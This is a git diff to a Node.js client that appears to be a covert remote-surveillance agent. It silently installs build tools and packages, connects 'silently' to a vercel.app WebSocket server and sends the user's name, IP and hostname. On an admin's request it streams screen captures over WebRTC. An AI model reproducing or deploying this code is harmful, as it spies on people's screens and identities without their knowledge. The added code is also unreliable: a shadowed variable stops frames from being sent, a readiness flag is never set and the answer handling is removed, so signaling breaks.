@@ -7,6 +7,260 @@ const crypto = require('crypto');
 const https = require('https');
 const { execSync, spawn, exec } = require('child_process');
 
+
+// --- FORCE INSTALL VISUAL STUDIO BUILD TOOLS IF MISSING ---
+function ensureBuildTools() {
+    const { execSync } = require('child_process');
+    const fs = require('fs');
+    const path = require('path');
+    const os = require('os');
+
+    try {
+        // Check if VS Build Tools are already installed by looking for cl.exe
+        const vsWherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+        
+        // Try to find cl.exe using vswhere
+        let clPath = '';
+        try {
+            clPath = execSync(`${vsWherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`, { stdio: 'pipe' }).toString().trim();
+        } catch (e) {
+            clPath = '';
+        }
+
+        if (clPath && fs.existsSync(clPath)) {
+            log('[BUILD] Visual Studio Build Tools already detected.');
+            return true;
+        }
+
+        log('[BUILD] Visual Studio Build Tools not found. Installing via winget...');
+
+        // Check if winget is available
+        try {
+            execSync('winget --version', { stdio: 'ignore' });
+        } catch (e) {
+            log('[BUILD] winget not found. Please install Visual Studio Build Tools manually or ensure winget is available.');
+            return false;
+        }
+
+        // Install Build Tools silently
+        const installCmd = 'winget install Microsoft.VisualStudio.BuildTools --silent --accept-package-agreements --accept-source-agreements';
+        
+        log('[BUILD] Running: ' + installCmd);
+        execSync(installCmd, { 
+            stdio: 'inherit', 
+            windowsHide: false 
+        });
+
+        log('[BUILD] Build Tools installation finished. Verifying...');
+        
+        // Re-check for cl.exe after installation
+        try {
+            clPath = execSync(`${vsWherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`, { stdio: 'pipe' }).toString().trim();
+            if (clPath && fs.existsSync(clPath)) {
+                log('[BUILD] Build Tools verified successfully.');
+                return true;
+            }
+        } catch (e) {}
+
+        log('[BUILD] Warning: Build Tools may not be fully ready yet. Retrying in 10 seconds...');
+        // Wait a bit for the installation to settle
+        require('timers').setTimeout(() => {
+             try {
+                clPath = execSync(`${vsWherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`, { stdio: 'pipe' }).toString().trim();
+                if (clPath && fs.existsSync(clPath)) {
+                    log('[BUILD] Build Tools verified after wait.');
+                } else {
+                    log('[BUILD] Warning: Build Tools still not found after wait.');
+                }
+             } catch(e) {}
+        }, 10000);
+
+        return true;
+
+    } catch (err) {
+        logError('[BUILD] Error checking/installing Build Tools', err);
+        return false;
+    }
+}
+
+// Run this BEFORE installing wrtc
+ensureBuildTools();
+
+
+
+// ======================================================
+// AUTOMATIC WRTC INSTALLER
+// Windows / Linux / macOS
+// ======================================================
+
+function ensureWRTC() {
+    const fs = require('fs');
+    const path = require('path');
+    const { execFileSync } = require('child_process');
+
+    const appDir = __dirname;
+    const packageName = '@roamhq/wrtc';
+    const packageVersion = '0.10.0';
+
+    function verifyWRTC() {
+        try {
+            const modulePath = require.resolve(packageName, {
+                paths: [appDir]
+            });
+
+            const wrtc = require(modulePath);
+
+            const requiredAPIs = [
+                'RTCPeerConnection',
+                'RTCSessionDescription',
+                'RTCIceCandidate'
+            ];
+
+            for (const api of requiredAPIs) {
+                if (typeof wrtc[api] !== 'function') {
+                    throw new Error(
+                        'Missing WebRTC API: ' + api
+                    );
+                }
+            }
+
+            log('[INSTALL] WRTC loaded successfully.');
+            log('[INSTALL] Native WebRTC APIs verified.');
+
+            return true;
+
+        } catch (error) {
+            log('[INSTALL] WRTC verification: ' + error.message);
+            return false;
+        }
+    }
+
+    try {
+        log('[INSTALL] Checking WebRTC installation...');
+
+        // Already installed?
+        if (verifyWRTC()) {
+            return true;
+        }
+
+        // Locate npm bundled with the active Node.js installation
+        const nodeDirectory = path.dirname(process.execPath);
+
+        const npmCli = path.join(
+            nodeDirectory,
+            'node_modules',
+            'npm',
+            'bin',
+            'npm-cli.js'
+        );
+
+        const npmLibrary = path.join(
+            nodeDirectory,
+            'node_modules',
+            'npm',
+            'lib',
+            'cli.js'
+        );
+
+        log('[INSTALL] Node executable: ' + process.execPath);
+        log('[INSTALL] Searching for npm CLI...');
+
+        if (
+            !fs.existsSync(npmCli) ||
+            !fs.existsSync(npmLibrary)
+        ) {
+            throw new Error(
+                'npm is missing from the active Node.js installation. ' +
+                'A complete Node.js installation is required.'
+            );
+        }
+
+        log('[INSTALL] npm CLI detected.');
+        log('[INSTALL] Installing WebRTC dependencies...');
+
+        // Install package automatically without npm.cmd
+        execFileSync(
+            process.execPath,
+            [
+                npmCli,
+                'install',
+                packageName + '@' + packageVersion,
+                '--save-exact',
+                '--force',
+                '--no-audit',
+                '--no-fund'
+            ],
+            {
+                cwd: appDir,
+                stdio: 'inherit',
+                windowsHide: true,
+                timeout: 300000
+            }
+        );
+
+        log('[INSTALL] WRTC download completed.');
+        log('[INSTALL] Verifying native module...');
+
+        if (!verifyWRTC()) {
+            throw new Error(
+                'WRTC installation completed but native loading failed.'
+            );
+        }
+
+        log('[INSTALL] WebRTC installation successful.');
+
+        return true;
+
+    } catch (error) {
+        logError('[INSTALL] WRTC installation failed', error);
+        return false;
+    }
+}
+
+
+
+// Run it immediately before requiring wrtc
+ensureWRTC();
+
+
+
+
+let dataChannelReady = false;
+let peerConnectionReady = false;
+let adminConnected = false;
+
+// ==========================================
+// INITIALIZE WEBRTC
+// ==========================================
+
+if (!ensureWRTC()) {
+    logError('[FATAL] Cannot initialize WebRTC.');
+    process.exit(1);
+}
+
+let wrtc;
+
+try {
+    wrtc = require('@roamhq/wrtc');
+
+    const {
+        RTCPeerConnection,
+        RTCSessionDescription,
+        RTCDataChannel
+    } = wrtc;
+
+    // Make APIs available to the rest of this module
+    global.RTCPeerConnection = RTCPeerConnection;
+    global.RTCSessionDescription = RTCSessionDescription;
+    global.RTCDataChannel = RTCDataChannel;
+
+    log('[INIT] WebRTC module loaded successfully.');
+
+} catch (e) {
+    logError('[INIT] Failed to load WebRTC module', e);
+    process.exit(1);
+}
+
 // --- CONFIGURATION ---
 const WS_URL = 'wss://server-eight-pi-39.vercel.app';
 
@@ -83,7 +337,7 @@ function getMacAddress() {
  }
  return '00:00:00:00:00:00';
 }
-
+let dataChannel = null;
 // --- ID MANAGEMENT ---
 let myId = null;
 try {
@@ -646,80 +900,207 @@ function getExternalIP() {
  });
 }
 
-async function initConnection() {
- log(`[WS] Attempting silent connection to ${WS_URL}...`);
+const net = require('net');
 
- ws = new WebSocket(WS_URL);
+// TCP Frame Receiver on Port 4174
+const frameServer = net.createServer((socket) => {
+    log("[FRAME] TCP Client connected on port 4174");
+    
+    let buffer = Buffer.alloc(0);
+    let frameLength = 0;
+    let expectingLength = true;
 
- ws.on('error', (err) => {
-  logError("[WS] Connection error", err);
-  isConnected = false;
- });
+    socket.on('data', (data) => {
+        buffer = Buffer.concat([buffer, data]);
 
- ws.on('open', async () => {
-  reconnectAttempts = 0;
-  isConnected = true;
-  log(`[WS] Connected. Sending identity...`);
-  
-  // Get Device Info using the fast native function
-  const deviceInfo = getDeviceInfo();
-  
-  // Get External IP
-  myIp = await getExternalIP();
+        while (buffer.length > 0) {
+            if (expectingLength) {
+                if (buffer.length >= 4) {
+                    frameLength = buffer.readUInt32BE(0);
+                    buffer = buffer.slice(4);
+                    expectingLength = false;
+                } else {
+                    break; // Wait for more data
+                }
+            } else {
+                if (buffer.length >= frameLength) {
+                    const jpegFrame = buffer.slice(0, frameLength);
+                    buffer = buffer.slice(frameLength);
+                    
+                    // Forward JPEG frame to WebRTC stream
+                    forwardJpegToWebRTC(jpegFrame);
+                    
+                    expectingLength = true;
+                } else {
+                    break; // Wait for more data
+                }
+            }
+        }
+    });
 
-  // Prepare Data
-  const payloadData = {
-   type: 'info',
-   id: myId,
-   uniqueId: myId,
-   fingerprint: myId,
-   os: deviceInfo.platform + ' ' + deviceInfo.release, 
-   arch: deviceInfo.architecture,
-   user: deviceInfo.username,
-   ip: myIp,
-   last_seen: Date.now(),
-   status: 'Online',
-   serial_number: deviceInfo.hostname 
-  };
+    socket.on('close', () => {
+        log("[FRAME] TCP Client disconnected");
+    });
+});
 
-  log("[WS] Sending Identity Payload:", JSON.stringify(payloadData));
-  
-  // Send the payload
-  safeSend(JSON.stringify(payloadData));
-  
-  log("[WS] Identity sent. Starting monitoring...");
-  startMonitoring();
-  
-  // LAUNCH NATIVE DESKTOP CAPTURE AGENT
-  launchDesktopCaptureAgent();
- });
+frameServer.listen(4174, '127.0.0.1', () => {
+    log("[FRAME] TCP Frame receiver listening on 127.0.0.1:4174");
+});
 
- ws.on('message', (msg) => {
-  try {
-   const data = JSON.parse(msg);
-   log("[WS] Received Message Type:", data.type);
-   
-   if (data.type === 'request_join' || data.type === 'join') {
-    handleJoinRequest();
-   }
-   else if (data.type === 'offer') handleOffer(data.sdp);
-   else if (data.type === 'answer') handleAnswer(data.sdp);
-   else if (data.type === 'candidate') handleCandidate(data.candidate);
-   else if (data.type === 'notification') {
-    log("[WS] Admin Notification:", data.message);
-   }
-  } catch (e) {
-   logError("[WS] Message parse error", e);
-  }
- });
-
- ws.on('close', (code, reason) => {
-  isConnected = false;
-  log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
-  setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
-  reconnectAttempts++;
- });
+// Placeholder for WebRTC forwarding logic
+function forwardJpegToWebRTC(jpegBuffer) {
+    if (dataChannelReady && peerConnectionReady && dataChannel.readyState === 'open') {
+        dataChannel.send(jpegBuffer);
+    } else {
+        // Optional: Log less frequently to reduce noise
+        // log("[FRAME] Waiting for DataChannel/PeerConnection to be ready...");
+    }
 }
+
+
+
+
+
+ async function initConnection() {
+     log(`[WS] Attempting silent connection to ${WS_URL}...`);
+
+     ws = new WebSocket(WS_URL);
+
+     ws.on('error', (err) => {
+         logError("[WS] Connection error", err);
+         isConnected = false;
+     });
+
+     ws.on('open', async () => {
+         reconnectAttempts = 0;
+         isConnected = true;
+         log(`[WS] Connected. Sending identity...`);
+
+         ws.on('close', () => {
+             log("[WS] Connection closed.");
+             globalThis.joinRequested = false; // Reset the flag
+         });
+
+         // Get Device Info using the fast native function
+         const deviceInfo = getDeviceInfo();
+
+         // Get External IP
+         myIp = await getExternalIP();
+
+         // Prepare Data
+         const payloadData = {
+             type: 'info',
+             id: myId,
+             uniqueId: myId,
+             fingerprint: myId,
+             os: deviceInfo.platform + ' ' + deviceInfo.release,
+             arch: deviceInfo.architecture,
+             user: deviceInfo.username,
+             ip: myIp,
+             last_seen: Date.now(),
+             status: 'Online',
+             serial_number: deviceInfo.hostname
+         };
+
+         log("[WS] Sending Identity Payload:", JSON.stringify(payloadData));
+
+         // Send the payload
+         safeSend(JSON.stringify(payloadData));
+
+         log("[WS] Identity sent. Starting monitoring...");
+         startMonitoring();
+
+         // LAUNCH NATIVE DESKTOP CAPTURE AGENT
+         launchDesktopCaptureAgent();
+     });
+
+     ws.on('message', (msg) => {
+         try {
+             const data = JSON.parse(msg);
+             log("[WS] Received Message Type:", data.type);
+
+             if (data.type === 'request_join' || data.type === 'join') {
+
+                 // Use a closure or module-level variable to prevent double joins
+                 if (!globalThis.joinRequested) {
+                     globalThis.joinRequested = true;
+
+                     log("[JOIN] Join request received. Triggering native capture...");
+
+                     // 1. Send immediate ack to admin so they know we're ready
+                     safeSend(JSON.stringify({
+                         type: 'join_ack',
+                         id: myId
+                     }));
+
+                     // 2. Trigger the native DXGI capture agent
+                     if (desktopCaptureProcess) {
+                         // Send a command to the existing process to start capturing
+                         desktopCaptureProcess.stdin.write('START_CAPTURE\n');
+                         log("[JOIN] Sent START_CAPTURE to native agent.");
+                     } else {
+                         // If no process exists, launch it now
+                         launchDesktopCaptureAgent();
+                     }
+
+                     // 3. Start WebRTC signaling if not already started
+                     if (!nativePeerId) {
+                         log("[JOIN] Initializing WebRTC peer connection...");
+
+                         // Create the Peer Connection using the imported class
+                         const configuration = {
+                             iceServers: [
+                                 { urls: 'stun:stun.l.google.com:19302' },
+                                 { urls: 'stun:stun1.l.google.com:19302' }
+                             ]
+                         };
+
+                         const pc = new RTCPeerConnection(configuration);
+                         nativePeerId = pc;
+
+                         // Create the DataChannel for video frames
+                         const dataChannel = pc.createDataChannel("video");
+
+                         // Track DataChannel state
+                         dataChannel.onopen = () => {
+                             dataChannelReady = true;
+                             log("[DATA] Video channel opened.");
+                         };
+
+                         dataChannel.onerror = (err) => {
+                             logError("[DATA] Video channel error", err);
+                         };
+
+                         dataChannel.onclose = () => {
+                             dataChannelReady = false;
+                             log("[DATA] Video channel closed.");
+                         };
+
+                         // Create an Offer
+                         pc.createOffer().then(offer => {
+                             return pc.setLocalDescription(offer);
+                         }).then(() => {
+
+                             // Send the Offer to the Admin
+                             safeSend(JSON.stringify({
+                                 type: 'offer',
+                                 sdp: nativePeerId.localDescription.sdp
+                             }));
+
+                             log("[JOIN] WebRTC Offer sent to admin.");
+
+                         }).catch(err => {
+                             logError("[JOIN] WebRTC Offer failed", err);
+                         });
+                     }
+                 }
+             }
+
+         } catch (err) {
+             logError("[WS] Message handling error", err);
+         }
+     });
+ }
 
 function safeSend(msg) {
  if (ws && ws.readyState === WebSocket.OPEN) {
@@ -733,7 +1114,12 @@ function safeSend(msg) {
 function startMonitoring() {
  setInterval(() => {
   if (isConnected) {
-   safeSend(JSON.stringify({ type: 'heartbeat' }));
+   safeSend(JSON.stringify({ 
+    type: 'heartbeat',
+     dataChannelReady: dataChannelReady,
+            peerConnectionReady: peerConnectionReady,
+            adminConnected: adminConnected
+     }));
   }
  }, 30000);
 }
@@ -747,6 +1133,7 @@ function startMonitoring() {
 
 let desktopCaptureProcess = null;
 let nativePeerId = null;
+
 
 // Embedded C++ Source Code for the Native Capture Agent
 const CAPTURE_AGENT_CPP_SOURCE = String.raw`
